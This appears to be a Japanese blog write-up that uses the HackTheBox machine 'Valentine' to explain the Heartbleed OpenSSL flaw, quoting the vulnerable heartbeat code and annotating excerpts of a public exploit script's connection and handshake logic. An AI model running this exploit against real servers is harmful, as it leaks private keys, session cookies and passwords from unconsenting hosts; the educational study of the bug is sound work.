@@ -1,0 +1,449 @@
+<!DOCTYPE html><html lang="ja"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>HackTheBox「Valentine」で学ぶ Heartbleed 脆弱性 | かえるのひみつきち</title><meta name="description" content="HackTheBoxのRetired Machine [valentine] を通して、Heartbleed 脆弱性について学びます。"><link rel="canonical" href="https://kashiwaba-yuki.com/hackthebox-linux-valentine/"><meta name="giscus:backlink" content="https://kashiwaba-yuki.com/hackthebox-linux-valentine/"><link rel="icon" type="image/png" href="/icon.png"><link rel="apple-touch-icon" href="/icon.png"><link rel="alternate" type="application/rss+xml" title="かえるのひみつきち" href="/rss.xml"><meta property="og:title" content="HackTheBox「Valentine」で学ぶ Heartbleed 脆弱性 | かえるのひみつきち"><meta property="og:description" content="HackTheBoxのRetired Machine [valentine] を通して、Heartbleed 脆弱性について学びます。"><meta property="og:site_name" content="かえるのひみつきち"><meta property="og:url" content="https://kashiwaba-yuki.com/hackthebox-linux-valentine/"><meta property="og:image" content="https://kashiwaba-yuki.com/media/cards/no-image.png"><meta property="og:type" content="article"><script>
+      try {
+        if (localStorage.getItem('theme') === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch {}
+    </script><link rel="stylesheet" href="/_astro/_..DrhQLvix.css"><link rel="stylesheet" href="/_astro/Layout.GfBs9s8v.css"></head><body><a class="skip" href="#main">本文へ</a><header class="site-header" id="top"><div class="wrap topbar"><a href="/" class="brand" aria-label="かえるのひみつきち"><img class="site-icon" src="/icon.png" width="50" height="50" alt=""></a><nav id="navigation" aria-label="メイン"><a lang="en" href="/">Home</a><a lang="en" href="/tags/">Tags</a><a lang="en" href="/archive/">Archive</a><a lang="en" href="/about/">Profile</a></nav><div class="tools"><button class="search-opener" aria-label="記事を検索" aria-haspopup="dialog"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><span>記事を検索</span><kbd>/</kbd></button><a class="language" href="/tag/english/"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-globe" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"></path><path d="M2 12h20"></path></svg>English</a><button class="icon-button theme" aria-label="ダークモード"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-moon moon" aria-hidden="true"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sun sun" aria-hidden="true"><circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path></svg></button><button class="icon-button nav-toggle" aria-label="メニュー" aria-expanded="false" aria-controls="navigation"><svg xmlns="http://www.w3.org/2000/svg" width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-menu" aria-hidden="true"><path d="M4 5h16"></path><path d="M4 12h16"></path><path d="M4 19h16"></path></svg></button></div></div></header><main id="main"><article class="reading"><a class="back" href="/"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-left" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> 記事一覧へ</a><header><h1>HackTheBox「Valentine」で学ぶ Heartbleed 脆弱性</h1><time datetime="2021-10-04T00:00:00.000Z"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-calendar-days" aria-hidden="true"><path d="M8 2v3"></path><path d="M16 2v3"></path><rect x="3" y="3" width="18" height="18" rx="2"></rect><path d="M3 9h18"></path><path d="M8 13h.01"></path><path d="M12 13h.01"></path><path d="M16 13h.01"></path><path d="M8 17h.01"></path><path d="M12 17h.01"></path><path d="M16 17h.01"></path></svg> 2021.10.04</time><div class="chips"><a href="/tag/hack-the-box/">HackTheBox</a><a href="/tag/linux/">Linux</a><a href="/tag/easy-box/">EasyBox</a></div></header><details class="toc" open><summary>もくじ</summary><a href="#本記事について">本記事について</a><a href="#もくじ">もくじ</a><a class="nested" href="#本記事のテーマ">本記事のテーマ</a><a href="#heartbleedcve-2014-0160-とは">Heartbleed(CVE-2014-0160) とは</a><a class="nested" href="#日本国内でも多くの攻撃を観測">日本国内でも多くの攻撃を観測</a><a class="nested" href="#heartbleedのメカニズム">Heartbleedのメカニズム</a><a href="#opensslの問題のコードを読んでみる">OpenSSLの問題のコードを読んでみる</a><a class="nested" href="#1-受け取ったデータの先頭1バイトをhbtypeとして取得">1. 受け取ったデータの先頭1バイトをhbtypeとして取得</a><a class="nested" href="#2-受け取ったデータの先頭2バイト目から3バイト目をpayloadペイロード長として取得">2. 受け取ったデータの先頭2バイト目から3バイト目をpayload(ペイロード長)として取得</a><a href="#hackthebox-valentine-を攻略する">HackTheBox [Valentine] を攻略する</a><a href="#heartbleed-の攻撃コードを読む">Heartbleed の攻撃コードを読む</a><a class="nested" href="#main関数">main関数</a><a class="nested" href="#create_hello関数">create_hello関数</a><a class="nested" href="#recvmsg関数">recvmsg関数</a><a class="nested" href="#create_hb関数">create_hb関数</a><a href="#おまけ脆弱なopensslをビルドする">おまけ：脆弱なOpenSSLをビルドする</a><a href="#おまけheartbeatリクエストとレスポンスを確認する">おまけ：Heartbeatリクエストとレスポンスを確認する</a><a href="#まとめ">まとめ</a><a href="#参考情報">参考情報</a><a class="nested" href="#book">BOOK</a><a class="nested" href="#web">WEB</a></details><div class="prose"><p>趣味で「Hack The Box」という、ペネトレーションテストの学習プラットフォームを利用してセキュリティについて学んでいます。
+「Hack The Box」のランクは、本記事執筆時点でProHackerです。</p>
+<img src="http://www.hackthebox.eu/badge/image/327080" alt="Hack The Box">
+<p>この記事では、HackTheBoxのマシン攻略を通して「Heartbleed(CVE-2014-0160)」に対する攻撃と、セキュリティ向上のための対処方法について勉強したことをまとめていきます。</p>
+<p>今回攻略するマシン「Valentine」は、僕がHackTheBoxで初めて攻略したマシンです。
+当時は何もわからない状態でWriteUpを見ながら解いたのですが、「Heartbleed(CVE-2014-0160)」の悪用について全く理解しないまま進めてしまったのがずっと心残りでした。</p>
+<p>そのため、今回は「Heartbleed(CVE-2014-0160)」の悪用についてちゃんと理解したいと思い、この記事を書きました。</p>
+<!-- omit in toc -->
+<h2 id="本記事について">本記事について</h2>
+<p><strong>本記事の内容は社会秩序に反する行為を推奨することを目的としたものではございません。</strong></p>
+<p>自身の所有する環境、もしくは許可された環境以外への攻撃の試行は、「不正アクセス行為の禁止等に関する法律（不正アクセス禁止法）」に違反する可能性があること、予めご留意ください。</p>
+<p>またすべての発言は所属団体ではなく個人に帰属します。</p>
+<!-- omit in toc -->
+<h2 id="もくじ">もくじ</h2>
+<ul>
+<li><a href="#heartbleedcve-2014-0160-%E3%81%A8%E3%81%AF">Heartbleed(CVE-2014-0160) とは</a>
+<ul>
+<li><a href="#%E6%97%A5%E6%9C%AC%E5%9B%BD%E5%86%85%E3%81%A7%E3%82%82%E5%A4%9A%E3%81%8F%E3%81%AE%E6%94%BB%E6%92%83%E3%82%92%E8%A6%B3%E6%B8%AC">日本国内でも多くの攻撃を観測</a></li>
+<li><a href="#heartbleed%E3%81%AE%E3%83%A1%E3%82%AB%E3%83%8B%E3%82%BA%E3%83%A0">Heartbleedのメカニズム</a></li>
+</ul>
+</li>
+<li><a href="#openssl%E3%81%AE%E5%95%8F%E9%A1%8C%E3%81%AE%E3%82%B3%E3%83%BC%E3%83%89%E3%82%92%E8%AA%AD%E3%82%93%E3%81%A7%E3%81%BF%E3%82%8B">OpenSSLの問題のコードを読んでみる</a>
+<ul>
+<li><a href="#1-%E5%8F%97%E3%81%91%E5%8F%96%E3%81%A3%E3%81%9F%E3%83%87%E3%83%BC%E3%82%BF%E3%81%AE%E5%85%88%E9%A0%AD1%E3%83%90%E3%82%A4%E3%83%88%E3%82%92hbtype%E3%81%A8%E3%81%97%E3%81%A6%E5%8F%96%E5%BE%97">1. 受け取ったデータの先頭1バイトをhbtypeとして取得</a></li>
+<li><a href="#2-%E5%8F%97%E3%81%91%E5%8F%96%E3%81%A3%E3%81%9F%E3%83%87%E3%83%BC%E3%82%BF%E3%81%AE%E5%85%88%E9%A0%AD2%E3%83%90%E3%82%A4%E3%83%88%E7%9B%AE%E3%81%8B%E3%82%893%E3%83%90%E3%82%A4%E3%83%88%E7%9B%AE%E3%82%92payload%E3%83%9A%E3%82%A4%E3%83%AD%E3%83%BC%E3%83%89%E9%95%B7%E3%81%A8%E3%81%97%E3%81%A6%E5%8F%96%E5%BE%97">2. 受け取ったデータの先頭2バイト目から3バイト目をpayload(ペイロード長)として取得</a></li>
+</ul>
+</li>
+<li><a href="#hackthebox-valentine-%E3%82%92%E6%94%BB%E7%95%A5%E3%81%99%E3%82%8B">HackTheBox [Valentine] を攻略する</a></li>
+<li><a href="#heartbleed-%E3%81%AE%E6%94%BB%E6%92%83%E3%82%B3%E3%83%BC%E3%83%89%E3%82%92%E8%AA%AD%E3%82%80">Heartbleed の攻撃コードを読む</a>
+<ul>
+<li><a href="#main%E9%96%A2%E6%95%B0">main関数</a>
+<ul>
+<li><a href="#1%E5%BC%95%E6%95%B0%E3%81%AE%E5%8F%97%E3%81%91%E5%8F%96%E3%82%8A">1．引数の受け取り</a></li>
+<li><a href="#2%E5%90%84%E3%83%90%E3%83%BC%E3%82%B8%E3%83%A7%E3%83%B3%E3%81%94%E3%81%A8%E3%81%AB%E3%82%B3%E3%83%8D%E3%82%AF%E3%82%B7%E3%83%A7%E3%83%B3%E3%82%92%E7%A2%BA%E7%AB%8B%E3%81%97create_hello%E9%96%A2%E6%95%B0%E3%82%92%E5%AE%9F%E8%A1%8C">2．各バージョンごとにコネクションを確立し、create_hello関数を実行</a></li>
+<li><a href="#3%E3%81%AA%E3%82%93%E3%82%84%E3%81%8B%E3%82%93%E3%82%84%E5%BF%9C%E7%AD%94%E3%83%81%E3%82%A7%E3%83%83%E3%82%AF">3．なんやかんや応答チェック</a></li>
+<li><a href="#4-exploit%E3%81%AE%E9%80%81%E4%BF%A1">4. exploitの送信</a></li>
+</ul>
+</li>
+<li><a href="#create_hello%E9%96%A2%E6%95%B0">create_hello関数</a></li>
+<li><a href="#recvmsg%E9%96%A2%E6%95%B0">recvmsg関数</a></li>
+<li><a href="#create_hb%E9%96%A2%E6%95%B0">create_hb関数</a></li>
+</ul>
+</li>
+<li><a href="#%E3%81%8A%E3%81%BE%E3%81%91%E8%84%86%E5%BC%B1%E3%81%AAopenssl%E3%82%92%E3%83%93%E3%83%AB%E3%83%89%E3%81%99%E3%82%8B">おまけ：脆弱なOpenSSLをビルドする</a></li>
+<li><a href="#%E3%81%8A%E3%81%BE%E3%81%91heartbeat%E3%83%AA%E3%82%AF%E3%82%A8%E3%82%B9%E3%83%88%E3%81%A8%E3%83%AC%E3%82%B9%E3%83%9D%E3%83%B3%E3%82%B9%E3%82%92%E7%A2%BA%E8%AA%8D%E3%81%99%E3%82%8B">おまけ：Heartbeatリクエストとレスポンスを確認する</a></li>
+<li><a href="#%E3%81%BE%E3%81%A8%E3%82%81">まとめ</a></li>
+<li><a href="#%E5%8F%82%E8%80%83%E6%83%85%E5%A0%B1">参考情報</a>
+<ul>
+<li><a href="#book">BOOK</a></li>
+<li><a href="#web">WEB</a></li>
+</ul>
+</li>
+</ul>
+<h3 id="本記事のテーマ">本記事のテーマ</h3>
+<p>今回のテーマは、「Heartbleed(CVE-2014-0160)」の再現を通して、脆弱性の詳細について学ぶことです。
+そのため、純粋なWriteUpではないこと、ご了承ください。</p>
+<h2 id="heartbleedcve-2014-0160-とは">Heartbleed(CVE-2014-0160) とは</h2>
+<p>「Heartbleed」とは、2014年に発覚し、猛威を振るったOpenSSLの脆弱性の名称です。
+当時、脆弱性のあるバージョンのOpenSSLがかなり普及していたこともあり、世界中で実際に多くの被害を出したことで知られています。</p>
+<blockquote>
+<p>ハートブリード（英語: Heartbleed）とは、2014年4月に発覚したオープンソース暗号ライブラリ「OpenSSL」のソフトウェア・バグのことである。当時、信頼された認証局から証明書が発行されているインターネット上のWebサーバの約17％（約50万台）で、この脆弱性が存在するHeartbeat拡張が有効になっており、サーバーの秘密鍵や利用者のセッション・クッキーやパスワードを盗み出すことが出来る可能性があった。</p>
+<p><a href="https://ja.wikipedia.org/wiki/%E3%83%8F%E3%83%BC%E3%83%88%E3%83%96%E3%83%AA%E3%83%BC%E3%83%89">ハートブリード - Wikipedia</a></p>
+</blockquote>
+<h3 id="日本国内でも多くの攻撃を観測">日本国内でも多くの攻撃を観測</h3>
+<ul>
+<li><a href="https://www.sbbit.jp/article/cont1/27881">三菱UFJニコスも被害を公表　Heartbleedで致命傷を負わないために ｜ビジネス+IT</a></li>
+<li><a href="https://enterprisezine.jp/iti/detail/6110">Heartbleed攻撃は脆弱性公開から1週間で100万件超--日本IBM「2014年上半期 Tokyo SOC情報分析レポート」 (1/2)：EnterpriseZine（エンタープライズジン）</a></li>
+</ul>
+<h3 id="heartbleedのメカニズム">Heartbleedのメカニズム</h3>
+<p>さて、実際に攻撃を実践するためには、Heartbleedの脆弱性がどのように悪用されるのかを知る必要があります。</p>
+<p><strong>Heartbleedは、OpenSSL1.0.1から実装された「heartbeat」という、通信相手が稼働しているかを確認するための機能のバグを悪用する脆弱性です。</strong></p>
+<p>「heartbeat」機能では、SSL通信の疎通確認のため、上限64KBの確認データを送信します。
+確認用データを受信した側は、そのデータをそのまま応答に使用し、確認用データを送信した側が応答を受信することで稼働確認を行います。</p>
+<p>この際問題となるのが、<strong>データを受信した側は確認データのサイズ上限の確認を行わない</strong>ことです。</p>
+<p>このバグによって、<strong>実際に送信しているペイロード長よりも大きな値を設定して送信するとバッファ上のペイロードがないメモリ領域まで読み込んでheartbeatレスポンスで応答する問題</strong>が発生します。</p>
+<p>これを利用することで、サーバ上の情報が意図しない形で抜き出されてしまいます。
+この脆弱性の怖い点としては、サーバ上の情報（秘密鍵含む）が流出する可能性があるのはもちろんですが、情報漏洩の痕跡が残りにくいことでしょうか。</p>
+<p>ユーザとしては、情報漏洩があったと仮定してパスワードなどの変更くらいしか対処法がなさそうです。</p>
+<h2 id="opensslの問題のコードを読んでみる">OpenSSLの問題のコードを読んでみる</h2>
+<p><a href="https://www.ipa.go.jp/security/ciadr/vul/20140408-openssl.html">OpenSSL の脆弱性対策について(CVE-2014-0160)：IPA 独立行政法人 情報処理推進機構</a>によると、以下のバージョンのOpenSSLがこの脆弱性の影響を受けるようです。</p>
+<ul>
+<li>OpenSSL 1.0.1 から 1.0.1f</li>
+<li>OpenSSL 1.0.2-beta から 1.0.2-beta1</li>
+</ul>
+<p>そのため、<a href="https://github.com/openssl/openssl">openssl/openssl: TLS/SSL and crypto library</a>から、問題のあるコードを読んでみることにしました。</p>
+<p>OpenSSLのリポジトリをcloneした後、<code>git checkout refs/tags/OpenSSL_1_0_1f</code>をたたくと、問題のブランチに移動できます。</p>
+<p>取得した古いソースコードから、<code>heartbeat</code>という文字列で検索をかけたところ、問題のある関数が見つかりました。</p>
+<p>では、ここからこの問題コードを読んでいきます。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"># t1_lib.c
+
+<span style="color:var(--astro-code-token-keyword)">#ifndef</span> <span style="color:var(--astro-code-token-function)">OPENSSL_NO_HEARTBEATS</span>
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">tls1_process_heartbeat</span>(SSL <span style="color:var(--astro-code-token-keyword)">*</span>s)
+{
+	<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>p <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-constant)">s</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span><span style="color:var(--astro-code-token-constant)">s3</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span>rrec.data[<span style="color:var(--astro-code-token-constant)">0</span>]<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">*</span>pl;
+	<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">short</span> hbtype;
+	<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span> payload;
+	<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span> padding <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">16</span>;<span style="color:var(--astro-code-token-comment)"> /* Use minimum padding */</span>
+
+<span style="color:var(--astro-code-token-comment)">	/* Read type and payload length first */</span>
+    <span style="color:var(--astro-code-token-comment)">// 1. 受け取ったデータの先頭1バイトをhbtypeとして取得</span>
+	hbtype <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">*</span>p<span style="color:var(--astro-code-token-keyword)">++</span>;
+    
+    <span style="color:var(--astro-code-token-comment)">// 2. 受け取ったデータの先頭2バイト目から3バイト目をpayload(ペイロード長)として取得</span>
+	<span style="color:var(--astro-code-token-function)">n2s(p</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> payload)</span>;
+	pl <span style="color:var(--astro-code-token-keyword)">=</span> p;
+・・・
+    <span style="color:var(--astro-code-token-keyword)">if</span> (hbtype <span style="color:var(--astro-code-token-keyword)">==</span> TLS1_HB_REQUEST)
+	{
+        ・・・
+		buffer <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">OPENSSL_malloc(</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-constant)">2</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-function)"> payload </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-function)"> padding)</span>;
+		bp <span style="color:var(--astro-code-token-keyword)">=</span> buffer;
+		
+<span style="color:var(--astro-code-token-comment)">		/* Enter response type, length and copy payload */</span>
+		<span style="color:var(--astro-code-token-keyword)">*</span>bp<span style="color:var(--astro-code-token-keyword)">++</span> <span style="color:var(--astro-code-token-keyword)">=</span> TLS1_HB_RESPONSE;
+		<span style="color:var(--astro-code-token-function)">s2n(payload</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> bp)</span>;
+        
+        <span style="color:var(--astro-code-token-comment)">// 3. memcpy 想定しないアドレスの情報まで抜き出してしまう</span>
+		<span style="color:var(--astro-code-token-function)">memcpy(bp</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> pl</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> payload)</span>;
+		bp <span style="color:var(--astro-code-token-keyword)">+=</span> payload;
+
+・・・
+</code></pre>
+<p>読みやすいように、コメントをつけておきました。</p>
+<p>まずは次の項目からです。</p>
+<h3 id="1-受け取ったデータの先頭1バイトをhbtypeとして取得">1. 受け取ったデータの先頭1バイトをhbtypeとして取得</h3>
+<p>heartbeatとして送られてきた<strong>データの先頭1バイト目には、そのデータが要求なのか、応答なのかを示す数値が格納されている</strong>ようで、これを取得しています。
+具体的には、ssl_3.hにて定義されていました。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">; ssl_3.h
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">TLS1_HB_REQUEST</span>		<span style="color:var(--astro-code-token-constant)">1</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">TLS1_HB_RESPONSE</span>	<span style="color:var(--astro-code-token-constant)">2</span>
+</code></pre>
+<h3 id="2-受け取ったデータの先頭2バイト目から3バイト目をpayloadペイロード長として取得">2. 受け取ったデータの先頭2バイト目から3バイト目をpayload(ペイロード長)として取得</h3>
+<p>次に、受け取ったデータの2バイト目から3バイト目を<code>n2s()</code>マクロで取得し、payloadに格納しています。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">n2s</span>(c<span style="color:var(--astro-code-token-punctuation)">,</span>s)	( ( s <span style="color:var(--astro-code-token-keyword)">=</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span>)(c[<span style="color:var(--astro-code-token-constant)">0</span>]))<span style="color:var(--astro-code-token-keyword)">&lt;&lt;</span> <span style="color:var(--astro-code-token-constant)">8</span>) <span style="color:var(--astro-code-token-keyword)">|</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span>)(c[<span style="color:var(--astro-code-token-constant)">1</span>]))) ) <span style="color:var(--astro-code-token-punctuation)">,</span> c<span style="color:var(--astro-code-token-keyword)">+=</span><span style="color:var(--astro-code-token-constant)">2</span>)
+</code></pre>
+<p>なぜこのようなことをしているのか疑問だったのですが、<strong>受け取ったデータの2バイト目から3バイト目には、payload全体のlengthが格納されている</strong>ようです。
+参考：<a href="https://stackabuse.com/heartbleed-bug-explained/">Heartbleed Bug Explained</a></p>
+<p>つまり、ここで取得したpayload長に対するバリデーションが存在しないままmemcpy関数にpayload長を与えてしまうことで、本来想定されていない領域の情報まで応答に含んでしまうようになるというわけです。
+参考：<a href="https://www.jpcert.or.jp/sc-rules/c-arr33-c.html">ARR33-C. コピーは必ず十分なサイズの記憶領域に対して行われることを保証する</a></p>
+<p>これで、脆弱性のメカニズムの概要はつかめたような気がしますが、最後に疑問が残ります。
+<strong>なぜ、Heartbleedの悪用で一度に得られる情報の最大値が64KBと言われているのでしょうか。</strong></p>
+<p>これは、ペイロード長として使用される枠が2バイトであるためです。
+ペイロード長を示すバイト列には、16進数で最大FFFFまでの値を挿入できます。</p>
+<p>2バイト=16bitで表現できるアドレスは64KBまでなので、<strong>Heartbleedの悪用で一度に取得できる情報の最大値も64KB</strong>という話です。</p>
+<h2 id="hackthebox-valentine-を攻略する">HackTheBox [Valentine] を攻略する</h2>
+<p>さて、Heartbleedの概要がつかめたところで、実際にこの脆弱性を悪用して、HackTheBox のEasyマシン、Valentineを攻略していきます。</p>
+<p>とはいえ、今回のテーマはHeartbleedに対する攻撃を再現することですので、攻略手法の大部分は割愛します。
+マシン攻略の詳細は、<a href="https://qiita.com/yukitsukai47">yukitsukai47</a>さんの<a href="https://qiita.com/yukitsukai47/items/e59407abd1e76fa48a24">Hack The Box[Valentine] -Writeup- - Qiita</a>が分かりやすいのでおすすめです。</p>
+<h2 id="heartbleed-の攻撃コードを読む">Heartbleed の攻撃コードを読む</h2>
+<p>公開されている攻撃コードを参考に、実際の悪用方法について理解していきたいと思います。</p>
+<p>攻撃コードは<a href="https://www.exploit-db.com/exploits/32764">exploit-db.com/exploits/32764</a>を参考にしました。</p>
+<p>コードの全体は貼りませんので、適宜上記のページを参照ください。</p>
+<h3 id="main関数">main関数</h3>
+<p>まずはmain関数部分を読んで、攻撃の流れを把握してみようと思います。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">main</span>():
+    <span style="color:var(--astro-code-token-comment)"># 1. 引数の受け取り</span>
+	opts<span style="color:var(--astro-code-token-punctuation)">,</span> args <span style="color:var(--astro-code-token-keyword)">=</span> options<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">parse_args</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+	<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(args)</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+		options<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">print_help</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+		<span style="color:var(--astro-code-token-keyword)">return</span>
+    
+    <span style="color:var(--astro-code-token-comment)"># 2. 各バージョンごとにコネクションを確立し、create_hello関数を実行</span>
+	<span style="color:var(--astro-code-token-keyword)">for</span> i <span style="color:var(--astro-code-token-keyword)">in</span> <span style="color:var(--astro-code-token-function)">range</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(version)):</span>
+		<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Trying '</span> <span style="color:var(--astro-code-token-keyword)">+</span> version<span style="color:var(--astro-code-token-punctuation)">[</span>i<span style="color:var(--astro-code-token-punctuation)">]</span>[<span style="color:var(--astro-code-token-constant)">0</span>] <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-string-expression)">'...'</span>
+		s <span style="color:var(--astro-code-token-keyword)">=</span> socket<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">socket</span><span style="color:var(--astro-code-token-punctuation)">(socket.AF_INET, socket.SOCK_STREAM)</span>
+		<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Connecting...'</span>
+		sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+		s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">connect</span><span style="color:var(--astro-code-token-punctuation)">((args[</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">], opts.port))</span>
+		<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Sending Client Hello...'</span>
+		sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+		s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">send</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">create_hello</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">]))</span>
+		<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Waiting for Server Hello...'</span>
+		sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+        
+        <span style="color:var(--astro-code-token-comment)"># 3．なんやかんや応答チェック</span>
+		<span style="color:var(--astro-code-token-keyword)">while</span> <span style="color:var(--astro-code-token-constant)">True</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+			typ<span style="color:var(--astro-code-token-punctuation)">,</span> ver<span style="color:var(--astro-code-token-punctuation)">,</span> pay <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">recvmsg</span><span style="color:var(--astro-code-token-punctuation)">(s)</span>
+			<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">None</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+				<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Server closed connection without sending Server Hello.'</span>
+				<span style="color:var(--astro-code-token-keyword)">return</span>
+			<span style="color:var(--astro-code-token-comment)"># Look for server hello done message.</span>
